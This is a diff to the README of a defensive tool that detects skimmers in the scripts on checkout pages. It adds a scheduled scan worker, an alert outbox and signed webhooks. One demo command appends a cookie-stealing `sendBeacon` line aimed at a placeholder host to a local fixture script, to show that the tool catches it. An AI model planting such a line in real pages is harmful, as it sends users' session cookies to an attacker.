@@ -12,7 +12,7 @@ code runs on your checkout page with your users' trust. script-sentinel keeps an
 every script your pages load, pins what each one should look like, and tells you when one
 changes and whether the change looks like a skimmer.
 
-> **Status: in active development (day 9 of 14).** Scans fetch your pages, inventory every
+> **Status: in active development (day 10 of 14).** Scans fetch your pages, inventory every
 > script they load, download and hash every script body, keep a version history per script,
 > check `integrity` attributes the way a browser does, and snapshot each page's security
 > headers. Every script is approved (with a written justification), rejected or pending,
@@ -32,8 +32,10 @@ changes and whether the change looks like a skimmer.
 > whether it is new. A CSP builder suggests a policy whose script sources come only from
 > the approved inventory, decides every script on every page against the deployed
 > enforced and report-only policies (so it can tell you what switching to enforcement
-> would break), and turns it all into a rollout checklist. See [docs/PLAN.md](docs/PLAN.md)
-> for the roadmap and [docs/PROGRESS.md](docs/PROGRESS.md) for the daily log.
+> would break), and turns it all into a rollout checklist. A worker runs each site's scans
+> on schedule (at most seven days apart), retries failures with backoff under PostgreSQL
+> advisory locks, and posts alerts from a transactional outbox to HMAC-signed webhooks,
+> as JSON or Slack messages. See [docs/PLAN.md](docs/PLAN.md) for the roadmap and [docs/PROGRESS.md](docs/PROGRESS.md) for the daily log.
 
 ## Why
 
@@ -66,7 +68,7 @@ changes and whether the change looks like a skimmer.
 | CSP reports | `report-uri` and Reporting API collector: schema validation, body-size and batch limits, a per-site rate limit charged per report, CORS for the site's own origins; reports normalized (queries, referrers and `data:` bodies never stored), extension noise and foreign pages dropped, duplicates folded into fingerprinted groups with counts | ✅ day 7 |
 | High-volume ingest | Three modes: direct (written in the request), buffered (an in-process buffer flushed in batches, bounded, `503` with `Retry-After` when full or while the database is down) and Kafka (published with `acks=all`, applied by `sentinel csp consume` with offsets stored in the same transaction, so redelivery never double-counts). Batches merge requests into one key-ordered upsert per group, safe for concurrent writers. Hourly rollups per directive and blocked host, compared with the previous window | ✅ day 8 |
 | CSP builder | A policy suggestion whose script sources come only from approved scripts (host sources at origin, directory or URL granularity, SHA-384 hashes for inline blocks and import maps, or a per-response nonce), plus report-derived sources for images, styles, fonts and frames above a report threshold; hosts named by high-severity findings are never added. Every source says where it came from, and what was left out says why. A CSP Level 3 evaluator decides each script on each page against the deployed enforced, `<meta>` and report-only policies, the suggestion and any candidate: approved scripts a policy would block, unapproved ones it lets run. A rollout checklist (static nonces, missing reporting, weak sources, pinned scripts without SRI, unexplained script violations) gates enforcement with `--fail-if-not-ready` | ✅ day 9 |
-| Worker and alerts | Scheduled scans, advisory locks, transactional outbox, HMAC-signed webhooks | day 10 |
+| Worker and alerts | `sentinel worker` scans each site when due (every `scan_interval_hours`, at most 168) and posts webhooks; any number of workers share a PostgreSQL database through advisory locks and `SKIP LOCKED`. Failed scans back off exponentially with jitter, alert once per streak after `SENTINEL_SCAN_FAILURE_ALERT_AFTER` failures, and announce the recovery. A scan's findings are queued in the scan's own transaction (a transactional outbox), then delivered at least once with retries, `Retry-After`, leases and a fencing check. Webhooks are signed with the Standard Webhooks HMAC-SHA256 scheme, filtered by site, event and severity, and sent as JSON or a Slack-compatible message. Schedules show 7-day (11.6.1) compliance; pause, resume and run-now | ✅ day 10 |
 | Dynamic scripts | Optional headless-browser renderer for runtime-injected scripts | day 11 |
 | Evidence | 6.4.3 / 11.6.1-style exports in JSON and Markdown; optional LLM diff explainer with a deterministic fake | day 12 |
 
@@ -78,13 +80,15 @@ flowchart LR
         sites["/v1/sites<br/>registry + allowlist"]
         csp["/v1/reports/csp/{site}<br/>CSP report collector"]
     end
-    worker["Scan worker<br/>(day 10)"] --> scanner["Scanner<br/>fetch → parse → hash"]
+    worker["Worker<br/>due sites · advisory locks<br/>retries with backoff"] --> scanner["Scanner<br/>fetch → parse → hash"]
     scans["/v1/sites/{name}/scans"] --> scanner
     scanner --> store[("PostgreSQL<br/>sites · pages · scripts<br/>versions · findings")]
     scanner --> policy["Authorization<br/>decisions · policies"]
     policy --> trail[("Audit trail<br/>hash-chained")]
     scanner --> diff["Change detection<br/>token diff · hosts · severity"]
-    diff --> findings["Findings"] --> outbox["Outbox<br/>(day 10)"] --> hooks["Signed webhooks"]
+    diff --> findings["Findings"] --> outbox[("Outbox<br/>same transaction as the scan")]
+    worker --> dispatcher["Dispatcher<br/>SKIP LOCKED · leases · retries"]
+    outbox --> dispatcher --> hooks["Webhooks<br/>HMAC-signed · JSON or Slack"]
     findings --> trail
     heur["Skimmer heuristics<br/>sinks · collection · wallets<br/>obfuscation · injection"] --> diff
     sites --> store
@@ -124,6 +128,12 @@ erDiagram
     SCRIPT_VERSION |o--o{ FINDING : "new body / previous body"
     SITE ||--o{ CSP_VIOLATION : "reports about"
     SITE ||--o{ CSP_ROLLUP : "hourly counts"
+    SITE ||--o| SCAN_SCHEDULE : "scanned when"
+    SCAN |o--o{ SCAN_SCHEDULE : "last scan"
+    SITE |o--o{ WEBHOOK : "alerts for (or all sites)"
+    SITE ||--o{ OUTBOX_EVENT : alerts
+    OUTBOX_EVENT ||--o{ WEBHOOK_DELIVERY : "sent as"
+    WEBHOOK ||--o{ WEBHOOK_DELIVERY : receives
     SITE {
         uuid id
         string name
@@ -227,6 +237,37 @@ erDiagram
         int partition
         bigint next_offset "applied up to here"
     }
+    SCAN_SCHEDULE {
+        datetime next_run_at
+        bool paused
+        datetime last_success_at "11.6.1: within 7 days"
+        int consecutive_failures
+        text last_error
+        bool failure_alerted "once per streak"
+    }
+    WEBHOOK {
+        string name
+        string url
+        string secret "whsec_..., shown once"
+        json events
+        enum min_severity
+        enum format "json | slack"
+        bool enabled
+    }
+    OUTBOX_EVENT {
+        enum kind "findings.raised | scan.failed | scan.recovered | webhook.test"
+        enum severity
+        string dedupe_key "unique"
+        string summary
+        json data "everything a message needs"
+    }
+    WEBHOOK_DELIVERY {
+        enum status "pending | delivered | failed"
+        int attempts
+        datetime next_attempt_at "or lease expiry"
+        int last_status_code
+        string last_error
+    }
     FINDING {
         string kind "script.added | script.changed | script.reformatted"
         enum severity "info | low | medium | high | critical"
@@ -262,6 +303,19 @@ Design notes:
   the snapshot instead of disappearing.
 - **No database transaction is held across the network.** A scan fetches first, then writes
   the scan, its snapshots and the inventory in one go.
+- **Alerts can't get lost or arrive for a scan that never happened.** A scan's findings
+  become one `findings.raised` event, inserted with a delivery per subscribed webhook in
+  the scan's own transaction. The worker posts deliveries afterwards: it claims them with
+  `FOR UPDATE SKIP LOCKED` and a compare-and-set on `next_attempt_at`, which also serves as
+  a lease, commits, and only then makes the HTTP request. A worker that dies mid-request
+  leaves the delivery to be retried once the lease expires; a late answer from it is
+  ignored, because the lease no longer matches (a fencing token). Delivery is at least
+  once, so receivers dedupe on `webhook-id`, which stays the same across retries.
+- **One scan per site at a time, across any number of workers.** Each scheduled scan holds
+  a session-level `pg_try_advisory_lock` on a dedicated autocommit connection (so no
+  transaction stays open for the scan's duration), and checks the site is still due once
+  it has the lock. A crashed worker's lock goes with its connection. SQLite has no
+  advisory locks, so there a process-local lock stands in: run one worker per SQLite file.
 - **Two hashes per body.** `sha384` covers the exact bytes (what Subresource Integrity
   checks). `normalized_sha384` covers the body's JavaScript tokens with comments dropped and
   whitespace collapsed (line breaks kept, because automatic semicolon insertion makes them
@@ -1148,6 +1202,99 @@ views are `GET /v1/sites/{name}/csp/suggestion`, `/csp/compare` and `/csp/checkl
 (Output from real runs against PostgreSQL 16. Lines marked `...` are trimmed, and so are
 some of the checklist's detail lines.)
 
+### Run the worker and get alerts
+
+`sentinel worker` scans every site when it is due and posts webhooks. Register a webhook
+first; its signing secret is shown once. Here a local receiver
+([`examples/webhook_receiver.py`](examples/webhook_receiver.py), which verifies every
+signature) answers `503` to its first request:
+
+```console
+$ uv run sentinel webhooks add ops http://127.0.0.1:9100/hooks --min-severity low
+ops                  enabled  json  >= low      (all sites)  http://127.0.0.1:9100/hooks
+    events: findings.raised, scan.failed, scan.recovered  secret: whsec_Ht8+…
+secret (store it now; it is not shown again): whsec_…
+$ uv run python examples/webhook_receiver.py --port 9100 --secret "$SECRET" --fail-first 1 &
+$ uv run sentinel schedule list
+demo                     every 168h  due now (never scanned)    last ok never
+$ uv run sentinel worker --once
+demo: scanned (completed scan 515c1d30-da20-48c2-8760-33903c40b552, 0 findings)
+$ uv run sentinel schedule list
+demo                     every 168h  next 2026-12-07 10:24Z     last ok 2026-11-30 10:24Z
+```
+
+`sentinel worker` without `--once` polls every `SENTINEL_WORKER_POLL_SECONDS` until it gets
+SIGINT or SIGTERM. Now the vendor tag is compromised, and the site is made due at once
+instead of in seven days:
+
+```console
+$ echo 'navigator.sendBeacon("https://collect.skim.test/c", document.cookie);' \
+    >> examples/fixture-cdn/analytics/v2/tag.js
+$ uv run sentinel schedule run-now demo
+demo                     every 168h  next 2026-11-30 10:24Z     last ok 2026-11-30 10:24Z
+$ uv run sentinel worker --once
+demo: scanned (completed scan 13fcf3a8-b892-4a1c-8d5f-02af8dd89033, 1 finding)
+webhooks: 0 delivered, 1 to retry, 0 failed
+$ uv run sentinel worker --once          # a second later (SENTINEL_WEBHOOK_RETRY_BASE_SECONDS=1)
+webhooks: 1 delivered, 0 to retry, 0 failed
+$ uv run sentinel webhooks deliveries ops
+2026-11-30 10:24:16Z  delivered ops              findings.raised  attempts 2 HTTP 204  a39a10f7-53b7-4cbc-a43e-c611460db14b
+$ uv run sentinel alerts list
+2026-11-30 10:24:16Z  high     findings.raised  1 new finding on demo (worst: high)  (to 1 webhook)
+```
+
+What the receiver got on the second attempt (trimmed with `jq`; both attempts carried the
+same `webhook-id`):
+
+```json
+{
+  "id": "a39a10f7-53b7-4cbc-a43e-c611460db14b",
+  "verified": true,
+  "answered": 204,
+  "payload": {
+    "type": "findings.raised",
+    "site": "demo",
+    "severity": "high",
+    "summary": "1 new finding on demo (worst: high)",
+    "text": ":rotating_light: *script-sentinel: 1 new finding on demo (worst: high)*\n• *high* script.changed: Script changed: http://127.0.0.1:8001/analytics/v2/tag.js",
+    "data": {
+      "scan_id": "13fcf3a8-b892-4a1c-8d5f-02af8dd89033",
+      "trigger": "schedule",
+      "total": 1,
+      "counts": { "high": 1 }
+    }
+  }
+}
+```
+
+With `--format slack` the body is just `text` and `blocks`, which a Slack incoming webhook
+accepts as is. Every request carries `webhook-id`, `webhook-timestamp` and
+`webhook-signature` (`v1,` + base64 HMAC-SHA256 of `id.timestamp.body`, keyed with the
+secret's base64 part), the [Standard Webhooks](https://www.standardwebhooks.com/) scheme,
+so its libraries can verify them; `script_sentinel.webhooks.verify()` does the same in
+Python. A site whose scans keep failing raises `scan.failed` (once per streak; here after
+one failure):
+
+```console
+$ SENTINEL_SCAN_FAILURE_ALERT_AFTER=1 uv run sentinel worker --once
+broken: failed (failed scan 11fc6229-928a-445d-be71-6dbf3d3997da, 0 findings): no page could be inventoried: http://127.0.0.1:8000/gone.html: http_error 404
+webhooks: 1 delivered, 0 to retry, 0 failed
+$ uv run sentinel schedule list
+broken                   every  24h  next 2026-11-30 10:28Z     last ok never  [1 failed in a row]
+    last error: no page could be inventoried: http://127.0.0.1:8000/gone.html: http_error 404
+demo                     every 168h  next 2026-12-07 10:24Z     last ok 2026-11-30 10:24Z
+$ uv run sentinel alerts list --kind scan.failed
+2026-11-30 10:24:22Z  high     scan.failed      the scheduled scan of broken failed  (to 1 webhook)
+```
+
+The failed scan is kept (it is evidence the check ran), the next attempt backs off
+exponentially (5 minutes, doubling, at most 6 hours and never past the interval), and the
+scan that ends the streak sends `scan.recovered`. `schedule list` flags a site as
+`OVERDUE` when it has had no successful scan for seven days (PCI DSS 11.6.1). Any scan,
+including `scan run` and the API, moves the schedule on. Also: `schedule pause|resume`,
+`webhooks update --disable` (pending deliveries wait), `webhooks test`, `webhooks
+rotate-secret` and `webhooks retry DELIVERY_ID`.
+
 ### The API
 
 Or run the API (interactive docs at `http://127.0.0.1:8080/docs`):
@@ -1242,12 +1389,23 @@ $ curl -s localhost:8080/v1/sites/demo/audit/verify | jq .
 | `GET` | `/v1/sites/{name}/csp/suggestion?page=…&granularity=origin\|directory\|url&nonce=…&from_reports=passive\|all\|none&min_reports=5&hours=168&report_uri=…` | A policy from the approved inventory and recent reports: the policy, ready-to-paste headers, each directive's sources with where they came from, excluded scripts, report candidates left out and why, SRI advice, warnings |
 | `GET` | `/v1/sites/{name}/csp/compare?candidate=…` (plus the suggestion's parameters) | Every script on every page decided against the page's enforced and report-only policies, the suggestion and the candidate; per-policy tallies of approved scripts blocked and unapproved ones allowed; reports in the window evaluated against the suggestion and the candidate |
 | `GET` | `/v1/sites/{name}/csp/checklist` (same parameters) | The rollout checklist: each step `pass`, `warn`, `fail` or `todo` with the items behind it, and `ready_to_enforce` |
+| `GET` | `/v1/schedules` | Every site's schedule: next run, last success, failures, last error, `overdue` (no successful scan in 7 days) |
+| `GET` | `/v1/sites/{name}/schedule` | One site's schedule |
+| `POST` | `/v1/sites/{name}/schedule/pause` \| `resume` \| `run-now` | Stop or resume scheduled scans, or make the site due on the worker's next poll |
+| `POST` | `/v1/webhooks` | Register a webhook (`name`, `url`, optional `site`, `events`, `min_severity`, `format`); `201` with the secret, shown only here |
+| `GET` | `/v1/webhooks` | Webhooks, with a secret hint only |
+| `GET`, `PATCH`, `DELETE` | `/v1/webhooks/{name}` | One webhook; change `url`, `events`, `min_severity`, `format`, `enabled`; remove it with its deliveries |
+| `POST` | `/v1/webhooks/{name}/rotate-secret` | A new secret, returned once |
+| `POST` | `/v1/webhooks/{name}/test` | Queue a `webhook.test` message for this webhook alone (`202`) |
+| `GET` | `/v1/webhooks/{name}/deliveries?status=…&limit=50` | Deliveries, newest first: status, attempts, next attempt, last status code or error |
+| `POST` | `/v1/deliveries/{id}/retry` | Send a failed delivery again (`409` if it was delivered) |
+| `GET` | `/v1/alerts?site=…&kind=…&limit=50` | Alerts the outbox raised, newest first, with how many webhooks each went to |
 | `GET` | `/v1/csp/ingest` | This process's ingest mode; for buffered: pending, flushes, written, dropped, refused, last error; for kafka: messages and reports published, failures |
 
 `PATCH /v1/sites/{name}` also accepts `respect_robots`. The `actor` on authorization and
 finding requests is recorded as given: the API has no authentication yet (day 13 adds it),
-so run it on a trusted network until then. A scan through the API runs inside the request
-for now; scheduled background scans arrive with the worker on day 10.
+so run it on a trusted network until then. A scan through the API runs inside the request;
+scheduled scans run in `sentinel worker`.
 
 ## Configuration
 
@@ -1277,6 +1435,15 @@ for now; scheduled background scans arrive with the worker on day 10.
 | `SENTINEL_KAFKA_TOPIC` | `sentinel.csp-reports` | Topic for the report queue |
 | `SENTINEL_KAFKA_CONSUMER_GROUP` | `script-sentinel` | Consumer group, and the key the applied offsets are stored under |
 | `SENTINEL_KAFKA_SEND_TIMEOUT_SECONDS` | `5` | How long a request waits for the broker before `503` |
+| `SENTINEL_WORKER_POLL_SECONDS` | `30` | How often `sentinel worker` looks for due scans and deliveries |
+| `SENTINEL_WORKER_SCAN_CONCURRENCY` | `2` | Sites one worker scans at once |
+| `SENTINEL_SCAN_RETRY_BASE_SECONDS` | `300` | First wait after a scheduled scan fails; doubles per failure |
+| `SENTINEL_SCAN_RETRY_MAX_SECONDS` | `21600` | Longest wait between retries (never past the site's interval) |
+| `SENTINEL_SCAN_FAILURE_ALERT_AFTER` | `3` | Failed scheduled scans in a row before a `scan.failed` alert |
+| `SENTINEL_WEBHOOK_TIMEOUT_SECONDS` | `10` | Deadline for one webhook request |
+| `SENTINEL_WEBHOOK_MAX_ATTEMPTS` | `8` | Attempts before a delivery is marked failed |
+| `SENTINEL_WEBHOOK_RETRY_BASE_SECONDS` | `30` | First wait after a failed delivery; doubles per attempt (or the endpoint's `Retry-After`, if longer) |
+| `SENTINEL_WEBHOOK_RETRY_MAX_SECONDS` | `3600` | Longest wait between deliveries |
 | `SENTINEL_ACTOR` | login name | Who the CLI records in the audit trail (`--actor` overrides it) |
 
 The default URL's credentials are local-development placeholders; set your own in production.
@@ -1297,7 +1464,10 @@ uv run pytest
 
 CI runs the same checks on Python 3.12 and 3.13 against SQLite, PostgreSQL 16 and a
 single-node Kafka 3.9 broker, builds the package, smoke-tests the CLI and API against
-PostgreSQL, the buffered and kafka ingest modes, and scans the fixture site.
+PostgreSQL, the buffered and kafka ingest modes, scans the fixture site, and runs the
+worker end to end: a baseline tick, the vendor compromised mid-run, a `findings.raised`
+alert that the example receiver verifies after one `503` and a retry, and two workers
+racing for one due site, of which exactly one scans it.
 
 Scanner tests run against two real HTTP servers on `127.0.0.1` (the shop and a vendor CDN on
 another origin) whose pages and scripts the tests change mid-run, plus `httpx.MockTransport`
@@ -1368,12 +1538,19 @@ src/script_sentinel/
                     resource checks, policy diffs and weaknesses
   csp_builder.py    the policy suggestion, the per-script comparison and the rollout
                     checklist
+  schedule.py       per-site schedules, retry backoff, failure alerts, advisory locks
+  outbox.py         alerts written in the transaction that caused them, fanned out to
+                    subscribed webhooks
+  webhooks.py       webhook registry, Standard Webhooks signatures, JSON and Slack
+                    rendering, the dispatcher (claims, leases, retries)
+  worker.py         the worker loop: due scans, then due deliveries
 examples/
   serve.py          serves the fixture shop and its CDN on two local origins
   fixture-site/     synthetic shop for the quick start and CI
   fixture-cdn/      the "third-party" scripts it loads
   csp-reports/      synthetic report-uri and Reporting API payloads
   csp_load.py       load generator for the report collector
+  webhook_receiver.py  a receiver that verifies signatures (demo and CI)
 tests/              pytest suite (SQLite always, PostgreSQL when configured)
   fixtures/heuristics/  synthetic skimmer and benign corpus with expected verdicts
 docs/               PLAN.md and PROGRESS.md
